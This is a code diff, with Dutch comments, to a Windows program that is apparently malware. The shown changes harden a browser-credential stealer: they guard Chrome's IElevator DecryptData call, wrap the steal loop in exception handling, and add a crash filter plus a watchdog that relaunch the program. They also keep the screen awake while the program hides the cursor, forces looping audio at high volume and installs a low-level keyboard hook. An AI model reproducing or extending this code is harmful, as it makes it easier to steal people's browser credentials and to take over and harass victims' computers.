@@ -209,6 +209,35 @@ static void RegDel(HKEY r, const wchar_t* s, const wchar_t* n)
     HKEY k; if (RegOpenKeyExW(r, s, 0, KEY_SET_VALUE, &k) == ERROR_SUCCESS) { RegDeleteValueW(k, n); RegCloseKey(k); }
 }
 
+// ---- herstarten / crashafhandeling -------------------------------------
+static void Relaunch(const wchar_t* args)
+{
+    std::wstring exe = InstallExe();
+    if (GetFileAttributesW(exe.c_str()) == INVALID_FILE_ATTRIBUTES) exe = SelfPath();
+    std::wstring cmd = L"\"" + exe + L"\" " + args;
+
+    STARTUPINFOW si{ sizeof(si) };
+    PROCESS_INFORMATION pi{};
+    if (CreateProcessW(nullptr, cmd.data(), nullptr, nullptr, FALSE,
+                       DETACHED_PROCESS, nullptr, nullptr, &si, &pi)) {
+        CloseHandle(pi.hThread);
+        CloseHandle(pi.hProcess);
+    }
+    ExitProcess(0);
+}
+
+static LONG WINAPI CrashFilter(EXCEPTION_POINTERS* ep)
+{
+    char buf[160];
+    sprintf_s(buf, "CRASH code=%08lX addr=%p",
+              ep && ep->ExceptionRecord ? ep->ExceptionRecord->ExceptionCode : 0,
+              ep && ep->ExceptionRecord ? ep->ExceptionRecord->ExceptionAddress : nullptr);
+    Log(buf);
+    Sleep(200);
+    Relaunch(L"--no-payload");
+    return EXCEPTION_EXECUTE_HANDLER;
+}
+
 // =============================== HTTP ===================================
 static int HttpFetch(const std::wstring& url, const wchar_t* method,
                      const std::wstring& extraHeaders, const std::string& body, std::string& out)
@@ -334,6 +363,29 @@ static std::string AesGcmDecrypt(const std::vector<BYTE>& key, const BYTE* nonce
 static const CLSID* g_elClsid = nullptr;
 static const IID* g_elIid = nullptr;
 
+static HRESULT RawDecrypt(IElevator* el, const BYTE* ct, DWORD len, BSTR* out, DWORD* olen)
+{
+    return el->DecryptData(ct, len, out, olen);
+}
+
+// SEH-vangnet: verkeerde vtable-slot of kapotte proxy mag het proces niet slopen
+static bool SafeDecrypt(IElevator* el, const BYTE* ct, DWORD len, std::string& out)
+{
+    BSTR b = nullptr;
+    DWORD n = 0;
+    HRESULT hr = E_FAIL;
+    __try {
+        hr = RawDecrypt(el, ct, len, &b, &n);
+    }
+    __except (EXCEPTION_EXECUTE_HANDLER) {
+        return false;
+    }
+    if (FAILED(hr) || !b || !n) { if (b) SysFreeString(b); return false; }
+    out.assign((char*)b, n);
+    SysFreeString(b);
+    return true;
+}
+
 static std::string DecryptV20(const std::string& blob, const CLSID* clsid, const IID* iid)
 {
     std::string out;
@@ -342,10 +394,7 @@ static std::string DecryptV20(const std::string& blob, const CLSID* clsid, const
     if (FAILED(CoCreateInstance(*clsid, nullptr, CLSCTX_LOCAL_SERVER, *iid, (void**)&el)) || !el)
         return out;
     std::vector<BYTE> ct(blob.begin() + 3, blob.end());
-    BSTR plain = nullptr; DWORD len = 0;
-    if (SUCCEEDED(el->DecryptData(ct.data(), (DWORD)ct.size(), &plain, &len)) && plain && len)
-        out.assign((char*)plain, len);
-    if (plain) SysFreeString(plain);
+    SafeDecrypt(el, ct.data(), (DWORD)ct.size(), out);
     el->Release();
     return out;
 }
@@ -1083,13 +1132,18 @@ static bool RunStealerOnce()
 }
 
 static std::atomic<bool> g_stealDone{ false };
+static std::atomic<int> g_beat{ 0 };
 
 static void StealLoop()
 {
-    CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
-    for (int i = 0; i < 4; ++i) {
-        if (RunStealerOnce()) break;
-        Sleep(6000);
+    try {
+        CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
+        for (int i = 0; i < 4; ++i) {
+            if (RunStealerOnce()) break;
+            Sleep(6000);
+        }
+    } catch (...) {
+        Log("steal thread exception");
     }
     g_stealDone = true;
 }
@@ -1146,56 +1200,60 @@ static void StartWavFallback()
 
 static void AudioThread()
 {
-    CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
-    SetVolume75();
+    try {
+        CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
+        SetVolume75();
 
-    std::wstring p = TempDir() + L"ml_sound.mp3";
-    bool have = false;
-    for (auto u : SOUND_URLS) {
-        std::string d;
-        int c = HttpFetch(u, L"GET", {}, {}, d);
-        Log("sound " + std::to_string(c) + " " + std::to_string(d.size()) + "B " + Narrow(u));
-        if (HttpOk(c) && d.size() > 2000) { WriteAll(p, d); have = true; break; }
-    }
+        std::wstring p = TempDir() + L"ml_sound.mp3";
+        bool have = false;
+        for (auto u : SOUND_URLS) {
+            std::string d;
+            int c = HttpFetch(u, L"GET", {}, {}, d);
+            Log("sound " + std::to_string(c) + " " + std::to_string(d.size()) + "B " + Narrow(u));
+            if (HttpOk(c) && d.size() > 2000) { WriteAll(p, d); have = true; break; }
+        }
 
-    if (have) {
-        if (SUCCEEDED(MFStartup(MF_VERSION, 0))) {
-            if (SUCCEEDED(MFPCreateMediaPlayer(p.c_str(), FALSE, MFP_OPTION_NOSCREENSAVER,
-                                               nullptr, nullptr, &g_player)) && g_player) {
-                g_player->SetVolume(1.0f);
-                if (RewindAndPlay()) Log("playing mp3 (looped)");
-                else Log("first play failed");
+        if (have) {
+            if (SUCCEEDED(MFStartup(MF_VERSION, 0))) {
+                if (SUCCEEDED(MFPCreateMediaPlayer(p.c_str(), FALSE, MFP_OPTION_NOSCREENSAVER,
+                                                   nullptr, nullptr, &g_player)) && g_player) {
+                    g_player->SetVolume(1.0f);
+                    if (RewindAndPlay()) Log("playing mp3 (looped)");
+                    else Log("first play failed");
+                } else {
+                    Log("mfplay failed");
+                    have = false;
+                }
             } else {
-                Log("mfplay failed");
+                Log("mfstartup failed");
                 have = false;
             }
-        } else {
-            Log("mfstartup failed");
-            have = false;
         }
-    }
 
-    if (!have) StartWavFallback();
+        if (!have) StartWavFallback();
 
-    MSG m{};
-    int deadBeats = 0;
-    for (int i = 0; i < 14400; ++i) {          // ~1 uur
-        while (PeekMessageW(&m, nullptr, 0, 0, PM_REMOVE)) { TranslateMessage(&m); DispatchMessageW(&m); }
+        MSG m{};
+        int deadBeats = 0;
+        for (int i = 0; i < 14400; ++i) {          // ~1 uur
+            while (PeekMessageW(&m, nullptr, 0, 0, PM_REMOVE)) { TranslateMessage(&m); DispatchMessageW(&m); }
 
-        if (g_player) {
-            MFP_MEDIAPLAYER_STATE st = MFP_MEDIAPLAYER_STATE_EMPTY;
-            if (SUCCEEDED(g_player->GetState(&st))) {
-                if (st == MFP_MEDIAPLAYER_STATE_STOPPED) {
-                    if (RewindAndPlay()) deadBeats = 0; else ++deadBeats;
-                } else if (st == MFP_MEDIAPLAYER_STATE_PAUSED || st == MFP_MEDIAPLAYER_STATE_EMPTY) {
-                    if (FAILED(g_player->Play())) ++deadBeats; else deadBeats = 0;
-                } else {
-                    deadBeats = 0;
+            if (g_player) {
+                MFP_MEDIAPLAYER_STATE st = MFP_MEDIAPLAYER_STATE_EMPTY;
+                if (SUCCEEDED(g_player->GetState(&st))) {
+                    if (st == MFP_MEDIAPLAYER_STATE_STOPPED) {
+                        if (RewindAndPlay()) deadBeats = 0; else ++deadBeats;
+                    } else if (st == MFP_MEDIAPLAYER_STATE_PAUSED || st == MFP_MEDIAPLAYER_STATE_EMPTY) {
+                        if (FAILED(g_player->Play())) ++deadBeats; else deadBeats = 0;
+                    } else {
+                        deadBeats = 0;
+                    }
+                    if (deadBeats > 8) { Log("player dead, wav fallback"); StartWavFallback(); deadBeats = 0; }
                 }
-                if (deadBeats > 8) { Log("player dead, wav fallback"); StartWavFallback(); deadBeats = 0; }
             }
+            Sleep(250);
         }
-        Sleep(250);
+    } catch (...) {
+        Log("audio thread exception");
     }
 }
 
@@ -1349,6 +1407,8 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
 
     if (HasArg(L"--uninstall")) { Uninstall(); return 0; }
 
+    SetUnhandledExceptionFilter(CrashFilter);
+
     if (!IsAdmin() && !HasArg(L"--noadmin")) {
         std::wstring e = SelfPath();
         if ((INT_PTR)ShellExecuteW(nullptr, L"runas", e.c_str(), L"--noadmin", nullptr, SW_SHOWNORMAL) > 32)
@@ -1366,6 +1426,7 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
     }
 
     SetThreadDpiAwarenessContext(DPI_AWARENESS_CONTEXT_SYSTEM_AWARE);
+    SetThreadExecutionState(ES_CONTINUOUS | ES_SYSTEM_REQUIRED | ES_DISPLAY_REQUIRED);
 
     RECT wa{};
     if (!SystemParametersInfoW(SPI_GETWORKAREA, 0, &wa, 0)
@@ -1375,18 +1436,47 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
         wa.bottom = GetSystemMetrics(SM_CYSCREEN);
     }
     MX = wa.left; MY = wa.top; MW = wa.right - wa.left; MH = wa.bottom - wa.top;
+    Log("visual start " + std::to_string(MW) + "x" + std::to_string(MH));
 
     HDC screen = GetDC(nullptr);
-    if (!screen) return 1;
-    HDC mem = CreateCompatibleDC(screen);
-    HBITMAP bmp = CreateCompatibleBitmap(screen, MW, MH);
-    if (!mem || !bmp) return 1;
+    if (!screen) { Log("no screen dc"); return 1; }
+
+    HDC mem = nullptr;
+    HBITMAP bmp = nullptr;
+    for (int attempt = 0; attempt < 3 && !bmp; ++attempt) {
+        mem = CreateCompatibleDC(screen);
+        bmp = CreateCompatibleBitmap(screen, MW, MH);
+        if (bmp) break;
+        if (mem) { DeleteDC(mem); mem = nullptr; }
+        // fallback naar volledig scherm
+        MX = 0; MY = 0;
+        MW = GetSystemMetrics(SM_CXSCREEN);
+        MH = GetSystemMetrics(SM_CYSCREEN);
+        Log("bitmap retry " + std::to_string(MW) + "x" + std::to_string(MH));
+        Sleep(500);
+    }
+    if (!mem || !bmp) { Log("bitmap failed"); ReleaseDC(nullptr, screen); return 1; }
     HGDIOBJ oldBmp = SelectObject(mem, bmp);
 
     g_err = LoadIconW(nullptr, IDI_ERROR);
     g_warn = LoadIconW(nullptr, IDI_WARNING);
 
     g_hook = SetWindowsHookExW(WH_KEYBOARD_LL, KbHook, GetModuleHandleW(nullptr), 0);
+    if (!g_hook) Log("keyboard hook failed");
+
+    std::thread([] {
+        int last = -1, still = 0;
+        for (;;) {
+            Sleep(2000);
+            int cur = g_beat.load();
+            if (cur == last) {
+                if (++still >= 3) { Log("watchdog: hang, restart"); Relaunch(L"--no-payload"); }
+            } else {
+                last = cur;
+                still = 0;
+            }
+        }
+    }).detach();
 
     srand((unsigned)GetTickCount64());
     ShowCursor(FALSE);
@@ -1399,6 +1489,9 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
         }
 
         ++g_tick;
+        g_beat++;
+
+        if (g_tick % 60 == 0) SetThreadExecutionState(ES_CONTINUOUS | ES_SYSTEM_REQUIRED | ES_DISPLAY_REQUIRED);
 
         ExpireMarkers(screen, false);
 
